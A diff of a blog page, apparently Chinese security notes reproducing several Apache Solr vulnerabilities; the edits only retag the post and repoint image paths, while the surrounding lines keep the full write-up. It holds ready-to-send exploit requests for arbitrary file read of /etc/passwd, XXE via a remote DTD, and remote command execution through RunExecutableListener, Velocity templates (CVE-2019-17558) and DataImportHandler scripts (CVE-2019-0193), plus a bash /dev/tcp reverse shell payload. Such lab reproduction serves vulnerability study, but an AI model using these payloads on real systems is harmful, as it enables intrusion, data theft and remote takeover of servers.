@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="web安全,框架漏洞,框架漏洞,Apache Solr,log4j,XXE,任意文件读取," />
+    <meta name="keywords" content="漏洞复现,漏洞复现," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/web%E5%AE%89%E5%85%A8/">
-            web安全
+          <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+            漏洞复现
           </a>
       </span>
     
@@ -253,18 +253,18 @@
     <div class="markdown-body">
       <h3 id="Apache-Solr-任意文件读取漏洞"><a href="#Apache-Solr-任意文件读取漏洞" class="headerlink" title="Apache Solr 任意文件读取漏洞"></a>Apache Solr 任意文件读取漏洞</h3><h6 id="简介："><a href="#简介：" class="headerlink" title="简介："></a>简介：</h6><p>Solr是一个独立的企业级搜索应用服务器，它对外提供类似于Web-service的API接口。用户可以通过http请求，向搜索引擎服务器提交一定格式的XML文件，生成索引；也可以通过Http Get操作提出查找请求，并得到XML格式的返回结果。<br>Apache-Solr任意文件读取漏洞漏洞，攻击者可以在未授权的情况下读取目标服务器敏感文件和相关内容。</p>
 <h6 id="影响版本"><a href="#影响版本" class="headerlink" title="影响版本"></a>影响版本</h6><p>Apache Solr &lt;&#x3D; 8.8.1</p>
-<h5 id="漏洞复现"><a href="#漏洞复现" class="headerlink" title="漏洞复现"></a>漏洞复现</h5><p><img src="/images/notes/018/image-20210318220112000.png" alt="image-20210318220112000"></p>
+<h5 id="漏洞复现"><a href="#漏洞复现" class="headerlink" title="漏洞复现"></a>漏洞复现</h5><p><img src="/images/notes/016/image-20210318220112000.png" alt="image-20210318220112000"></p>
 <p>1.获取core的信息：主要是获取到name，获取到两个name：分别是”interested-party”，”work”。<br>payload:</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://xxx.xx.xx.xx:8983/solr/admin/cores?indexInfo=false&amp;wt=json</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/018/image-20210318220112001.png" alt="image-20210318220112001"></p>
+<p><img src="/images/notes/016/image-20210318220112001.png" alt="image-20210318220112001"></p>
 <p>2.构造数据包payload，post提交 &#x2F;solr&#x2F;name&#x2F;config 发送，返回结果具有特征的可能存在该漏洞</p>
-<p><img src="/images/notes/018/image-20210318220112002.png" alt="image-20210318220112002"></p>
+<p><img src="/images/notes/016/image-20210318220112002.png" alt="image-20210318220112002"></p>
 <p>具体POST数据包</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">POST /solr/work/config HTTP/1.1</span><br><span class="line">Host: xxx.xxx.xxx.xx:8983</span><br><span class="line">Content-Length: 86</span><br><span class="line">Cache-Control: max-age=0</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">Origin: xxx.xxx.xxx.xx:8983</span><br><span class="line">Content-Type: application/json</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.82 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Referer: http://xxx.xxx.xxx.xx:8983/solr/work/config</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7,zh-TW;q=0.6</span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">&#123;&quot;set-property&quot;:&#123;&quot;requestDispatcher.requestParsers.enableRemoteStreaming&quot;:true&#125;&#125;</span><br></pre></td></tr></table></figure>
 
 <p>3.进一步读取文件，确认漏洞。读取linux &#x2F;etc&#x2F;passwd 文件，成功读取存在该漏洞</p>
-<p><img src="/images/notes/018/image-20210318220112003.png" alt="image-20210318220112003"></p>
+<p><img src="/images/notes/016/image-20210318220112003.png" alt="image-20210318220112003"></p>
 <p>payload数据包</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">POST /solr/work/debug/dump?param=ContentStreams HTTP/1.1</span><br><span class="line">Host: xxx.xxx.xxx.xx:8983</span><br><span class="line">Content-Length: 35</span><br><span class="line">Cache-Control: max-age=0</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">Origin: xxx.xxx.xxx.xx:8983</span><br><span class="line">Content-Type: application/x-www-form-urlencoded</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.82 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Referer: http://xxx.xxx.xxx.xx:8983/solr/work/config</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7,zh-TW;q=0.6</span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">stream.url=file:///etc/passwd</span><br></pre></td></tr></table></figure>
 
@@ -293,7 +293,7 @@
 <h5 id="xxe漏洞复现"><a href="#xxe漏洞复现" class="headerlink" title="xxe漏洞复现"></a>xxe漏洞复现</h5><p>1.构造远程加载dtd文件，kali，&#x2F;var&#x2F;www&#x2F;html&#x2F;下创建dtd后缀文件，里面设置XXEpayload读取文件，之后启动apache2服务</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">&lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;</span><br><span class="line">&lt;!ENTITY % ent &quot;&lt;!ENTITY data SYSTEM &#x27;:%file;&#x27;&gt;&quot;&gt;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/018/image-20210323162717000.png" alt="image-20210323162717000"></p>
+<p><img src="/images/notes/016/image-20210323162717000.png" alt="image-20210323162717000"></p>
 <ol start="2">
 <li>solr 请求url为下面的地址，其中xml的代码需要进行url编码，请求</li>
 </ol>
@@ -302,54 +302,54 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">GET /solr/demo/select?&amp;q=%3c%3fxml+version%3d%221.0%22+%3f%3e%3c!DOCTYPE+root%5b%3c!ENTITY+%25+ext+SYSTEM+%22http%3a%2f%2f192.168.2.202%2ftest.dtd%22%3e%25ext%3b%25ent%3b%5d%3e%3cr%3e%26data%3b%3c%2fr%3e&amp;wt=xml&amp;defType=xmlparser HTTP/1.1</span><br><span class="line">Host: 192.168.2.245:8983</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.90 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9</span><br><span class="line">Connection: close</span><br></pre></td></tr></table></figure>
 
 <p>读取到&#x2F;etc&#x2F;passwd文件</p>
-<p><img src="/images/notes/018/image-20210323162717001.png" alt="image-20210323162717001"></p>
+<p><img src="/images/notes/016/image-20210323162717001.png" alt="image-20210323162717001"></p>
 <h5 id="rce漏洞复现"><a href="#rce漏洞复现" class="headerlink" title="rce漏洞复现"></a>rce漏洞复现</h5><ol>
 <li></li>
 </ol>
 <p>利用原理：<strong>通过solr.RunExecutableListener 创建shell文件执行命令</strong><br>创建一个listener，其中设置exe的值为我们想执行的命令，args的值是命令参数，name是后面更新的id</p>
-<p><img src="/images/notes/018/image-20210323162717002.png" alt="image-20210323162717002"></p>
+<p><img src="/images/notes/016/image-20210323162717002.png" alt="image-20210323162717002"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">数据包 </span><br><span class="line">POST /solr/demo/config HTTP/1.1</span><br><span class="line">Host: 192.168.2.245:8983</span><br><span class="line">Accept: */*</span><br><span class="line">Accept-Language: en</span><br><span class="line">Content-Type: application/json</span><br><span class="line">User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)</span><br><span class="line">Connection: close</span><br><span class="line">Content-Length: 165</span><br><span class="line"></span><br><span class="line">&#123;&quot;add-listener&quot;:&#123;&quot;event&quot;:&quot;postCommit&quot;,&quot;name&quot;:&quot;newlistener&quot;,&quot;class&quot;:&quot;solr.RunExecutableListener&quot;,&quot;exe&quot;:&quot;sh&quot;,&quot;dir&quot;:&quot;/bin/&quot;,&quot;args&quot;:[&quot;-c&quot;, &quot;touch /tmp/cve-2017-12629&quot;]&#125;&#125;</span><br></pre></td></tr></table></figure>
 
 <p>2.进行update操作，触发刚才添加的listener，这里需要多发送两次post请求，</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">POST /solr/demo/update HTTP/1.1</span><br><span class="line">Host: 192.168.2.245:8983</span><br><span class="line">Accept: */*</span><br><span class="line">Accept-Language: en</span><br><span class="line">User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)</span><br><span class="line">Connection: close</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Content-Length: 15</span><br><span class="line"></span><br><span class="line">[&#123;&quot;id&quot;:&quot;test&quot;&#125;]</span><br></pre></td></tr></table></figure>
 
 <p>3.进到容器查看，已经创建成功</p>
-<p><img src="/images/notes/018/image-20210323162717003.png" alt="image-20210323162717003"></p>
+<p><img src="/images/notes/016/image-20210323162717003.png" alt="image-20210323162717003"></p>
 <p>问题：有的环境写不进去</p>
 <h3 id="CVE-2019-17558-远程命令执行"><a href="#CVE-2019-17558-远程命令执行" class="headerlink" title="CVE-2019-17558 远程命令执行"></a>CVE-2019-17558 远程命令执行</h3><h5 id="漏洞影响"><a href="#漏洞影响" class="headerlink" title="漏洞影响"></a>漏洞影响</h5><p>Apache Solr 8.1.1~8.2.0</p>
 <h5 id="漏洞复现-1"><a href="#漏洞复现-1" class="headerlink" title="漏洞复现"></a>漏洞复现</h5><p>1.查看所有内核名称</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.2.245:8983/solr/admin/cores?indexInfo=false&amp;wt=json</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/018/image-20210324132109000.png" alt="image-20210324132109000"></p>
+<p><img src="/images/notes/016/image-20210324132109000.png" alt="image-20210324132109000"></p>
 <p>2.启用配置 <code>params.resource.loader.enabled</code></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">POST /solr/demo/config HTTP/1.1</span><br><span class="line">Host: 192.168.2.245:8983</span><br><span class="line">Content-Type: application/json</span><br><span class="line">Content-Length: 259</span><br><span class="line"></span><br><span class="line">&#123;</span><br><span class="line">  &quot;update-queryresponsewriter&quot;: &#123;</span><br><span class="line">    &quot;startup&quot;: &quot;lazy&quot;,</span><br><span class="line">    &quot;name&quot;: &quot;velocity&quot;,</span><br><span class="line">    &quot;class&quot;: &quot;solr.VelocityResponseWriter&quot;,</span><br><span class="line">    &quot;template.base.dir&quot;: &quot;&quot;,</span><br><span class="line">    &quot;solr.resource.loader.enabled&quot;: &quot;true&quot;,</span><br><span class="line">    &quot;params.resource.loader.enabled&quot;: &quot;true&quot;</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
 <p>数据包发送，返回200 状态码</p>
-<p><img src="/images/notes/018/image-20210324132109001.png" alt="image-20210324132109001"></p>
+<p><img src="/images/notes/016/image-20210324132109001.png" alt="image-20210324132109001"></p>
 <p>3.查看是否开启成功，访问 <a target="_blank" rel="noopener" href="http://192.168.2.245:8983/solr/demo/config">http://192.168.2.245:8983/solr/demo/config</a>，成功开启</p>
-<p><img src="/images/notes/018/image-20210324132109002.png" alt="image-20210324132109002"></p>
+<p><img src="/images/notes/016/image-20210324132109002.png" alt="image-20210324132109002"></p>
 <ol start="4">
 <li>Velocity模板执行命令<code>id，修改exec执行内容课执行其他命令</code></li>
 </ol>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.2.245:8983/solr/demo/select?q=1&amp;&amp;wt=velocity&amp;v.template=custom&amp;v.template.custom=%23set($x=%27%27)+%23set($rt=$x.class.forName(%27java.lang.Runtime%27))</span><br><span class="line">+%23set($chr=$x.class.forName(%27java.lang.Character%27))+%23set($str=$x.class.forName(%27java.lang.String%27))+%23set($ex=$rt.getRuntime().exec(%27id%27))+$ex.waitFor()</span><br><span class="line">+%23set($out=$ex.getInputStream())+%23foreach($i+in+[1..$out.available()])$str.valueOf($chr.toChars($out.read()))%23end</span><br></pre></td></tr></table></figure>
 
 <p>成功执行</p>
-<p><img src="/images/notes/018/image-20210324132109003.png" alt="image-20210324132109003"></p>
-<p><img src="/images/notes/018/image-20210324132109004.png" alt="image-20210324132109004"></p>
+<p><img src="/images/notes/016/image-20210324132109003.png" alt="image-20210324132109003"></p>
+<p><img src="/images/notes/016/image-20210324132109004.png" alt="image-20210324132109004"></p>
 <h3 id="cve-2019-0193（远程命令执行）"><a href="#cve-2019-0193（远程命令执行）" class="headerlink" title="cve-2019-0193（远程命令执行）"></a>cve-2019-0193（远程命令执行）</h3><h4 id="漏洞描述-1"><a href="#漏洞描述-1" class="headerlink" title="漏洞描述"></a>漏洞描述</h4><p>Apache Solr搜索服务，它是一个独立的企业级搜索应用服务器，它对外提供类似于Web-service的API接口，用户可以通过http请求，向搜索引擎服务器提交一定格式的XML文件，生成索引（solr 中索引库用 core 表示）；也可以通过Http Get操作提出查找请求，并得到XML格式的返回结果。<br>2019年8月1日，Apache Solr官方发布了CVE-2019-0193漏洞预警，此次漏洞出现在Apache Solr的 DataImportHandler，通过 DataImportHandler 可以从数据库和其他源中批量把数据导入索引库中，它具有一个功能，其中所有的DIH配置都可以通过外部请求的dataConfig参数来设置。由于DIH配置可以包含脚本，当solr开启了 DataImportHandler 功能后，攻击者可以通过构造危险的请求，从而造成远程命令执行。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.2.245:8983/solr/test1/select?q=1&amp;&amp;wt=velocity&amp;v.template=custom&amp;v.template.custom=%23set($x=%27%27)+%23set($rt=$x.class.forName(%27java.lang.Runtime%27))+%23set($chr=$x.class.forName(%27java.lang.Character%27))+%23set($str=$x.class.forName(%27java.lang.String%27))+%23set($ex=$rt.getRuntime().exec(%27id%27))+$ex.waitFor()+%23set($out=$ex.getInputStream())+%23foreach($i+in+[1..$out.available()])$str.valueOf($chr.toChars($out.read()))%23end</span><br></pre></td></tr></table></figure>
 
 <p>影响范围：Apache Solr &lt; 8.2.0。</p>
 <h4 id="漏洞复现-2"><a href="#漏洞复现-2" class="headerlink" title="漏洞复现"></a>漏洞复现</h4><h5 id="漏洞环境搭建"><a href="#漏洞环境搭建" class="headerlink" title="漏洞环境搭建"></a>漏洞环境搭建</h5><p>vulhub一键搭建启动完后</p>
-<p><img src="/images/notes/018/image-20210324002035000.png" alt="image-20210324002035000"></p>
+<p><img src="/images/notes/016/image-20210324002035000.png" alt="image-20210324002035000"></p>
 <p>在ubuntu里面创建一个名为test1的核心</p>
-<p><img src="/images/notes/018/image-20210324002035001.png" alt="image-20210324002035001"></p>
+<p><img src="/images/notes/016/image-20210324002035001.png" alt="image-20210324002035001"></p>
 <p>接着在刚才创建的索引库test选择dataimport模块，选择开启debug模式，如果 solr 开启了debug，即debug&#x3D;true，那么就可以通过 http 请求动态的指定dataConfig.xml 的内容了</p>
-<p><img src="/images/notes/018/image-20210324002035002.png" alt="image-20210324002035002"></p>
+<p><img src="/images/notes/016/image-20210324002035002.png" alt="image-20210324002035002"></p>
 <p>第6步执行成功，查看靶机tmp目录，命令执行成功</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">创建文件poc</span><br><span class="line">&lt;dataConfig&gt;</span><br><span class="line">  &lt;dataSource type=&quot;URLDataSource&quot;/&gt;</span><br><span class="line">  &lt;script&gt;&lt;![CDATA[</span><br><span class="line">          function poc()&#123; java.lang.Runtime.getRuntime().exec(&quot;touch /tmp/success&quot;);</span><br><span class="line">          &#125;</span><br><span class="line">  ]]&gt;&lt;/script&gt;</span><br><span class="line">  &lt;document&gt;</span><br><span class="line">    &lt;entity name=&quot;stackoverflow&quot;</span><br><span class="line">            url=&quot;https://stackoverflow.com/feeds/tag/solr&quot;</span><br><span class="line">            processor=&quot;XPathEntityProcessor&quot;</span><br><span class="line">            forEach=&quot;/feed&quot;</span><br><span class="line">            transformer=&quot;script:poc&quot; /&gt;</span><br><span class="line">  &lt;/document&gt;</span><br><span class="line">&lt;/dataConfig&gt;</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/018/image-20210324002035003.png" alt="image-20210324002035003"></p>
+<p><img src="/images/notes/016/image-20210324002035003.png" alt="image-20210324002035003"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">反弹shell </span><br><span class="line">&lt;dataConfig&gt;</span><br><span class="line">  &lt;dataSource type=&quot;URLDataSource&quot;/&gt;</span><br><span class="line">  &lt;script&gt;&lt;![CDATA[</span><br><span class="line">          function poc()&#123; java.lang.Runtime.getRuntime().exec(&quot;/bin/bash &gt;&amp; /dev/tcp/ip 1234 0&gt;&amp;1&quot;);</span><br><span class="line">          &#125;</span><br><span class="line">  ]]&gt;&lt;/script&gt;</span><br><span class="line">  &lt;document&gt;</span><br><span class="line">    &lt;entity name=&quot;stackoverflow&quot;</span><br><span class="line">            url=&quot;https://stackoverflow.com/feeds/tag/solr&quot;</span><br><span class="line">            processor=&quot;XPathEntityProcessor&quot;</span><br><span class="line">            forEach=&quot;/feed&quot;</span><br><span class="line">            transformer=&quot;script:poc&quot; /&gt;</span><br><span class="line">  &lt;/document&gt;</span><br><span class="line">&lt;/dataConfig&gt;</span><br></pre></td></tr></table></figure>
 
 
@@ -394,32 +394,8 @@
           <i class="iconfont icon-06tags"></i>标签: 
           
           <span class="span--tag">
-            <a href="/tags/%E6%A1%86%E6%9E%B6%E6%BC%8F%E6%B4%9E/">
-              #框架漏洞
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/Apache-Solr/">
-              #Apache Solr
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/log4j/">
-              #log4j
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/XXE/">
-              #XXE
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96/">
-              #任意文件读取
+            <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/">
+              #漏洞复现
             </a>
           </span>
           
